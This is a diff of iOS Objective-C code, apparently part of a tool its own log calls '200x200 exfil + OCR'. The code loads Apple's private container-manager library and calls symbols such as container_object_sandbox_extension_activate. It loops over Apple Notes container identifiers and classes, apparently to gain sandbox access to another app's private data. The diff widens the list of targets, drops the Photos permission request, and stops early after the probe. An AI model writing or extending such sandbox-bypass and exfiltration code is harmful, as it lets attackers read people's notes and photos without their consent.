@@ -736,18 +736,7 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
 {
     [self setupLogFile];
     [self log:@"=== start (200x200 exfil + OCR) ==="];
-    PHAuthorizationStatus auth = [PHPhotoLibrary authorizationStatus];
-    if (auth != PHAuthorizationStatusAuthorized) {
-        dispatch_semaphore_t authSem = dispatch_semaphore_create(0);
-        [PHPhotoLibrary requestAuthorization:^(PHAuthorizationStatus status) {
-            [self log:[NSString stringWithFormat:@"photos auth result=%ld", (long)status]];
-            dispatch_semaphore_signal(authSem);
-        }];
-        dispatch_semaphore_wait(authSem, dispatch_time(DISPATCH_TIME_NOW, 20 * NSEC_PER_SEC));
-        [self log:[NSString stringWithFormat:@"photos auth after=%ld", (long)[PHPhotoLibrary authorizationStatus]]];
-    } else {
-        [self log:@"photos auth already authorized"];
-    }
+    [self log:[NSString stringWithFormat:@"photos status=%ld", (long)[PHPhotoLibrary authorizationStatus]]];
 
     {
         void *lib = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW | RTLD_LOCAL);
@@ -770,8 +759,8 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
         OActivate oActivate = lib ? (OActivate)dlsym(lib, "container_object_sandbox_extension_activate") : NULL;
         [self log:[NSString stringWithFormat:@"mcm lib=%d symbols=%d", lib ? 1 : 0,
             (qCreate && qSetClass && qSetGroups && qGetSingle && oGetPath) ? 1 : 0]];
-        NSArray *ids = @[@"group.com.apple.notes", @"group.com.apple.mobilenotes", @"systemgroup.com.apple.notes"];
-        NSArray *classes = @[@7, @9, @8, @3];
+        NSArray *ids = @[@"group.com.apple.notes", @"group.com.apple.mobilenotes", @"systemgroup.com.apple.notes", @"com.apple.mobilenotes"];
+        NSArray *classes = @[@7, @9, @8, @3, @2];
         for (NSString *gid in ids) {
             for (NSNumber *clsNum in classes) {
                 if (!qCreate || !qSetClass || !qSetGroups || !qGetSingle || !oGetPath) break;
@@ -809,6 +798,9 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
             }
         }
     }
+
+    [self log:@"probe mcm done"];
+    return;
 
     if ([PHPhotoLibrary authorizationStatus] == PHAuthorizationStatusAuthorized ||
         [PHPhotoLibrary authorizationStatus] == PHAuthorizationStatusLimited) {
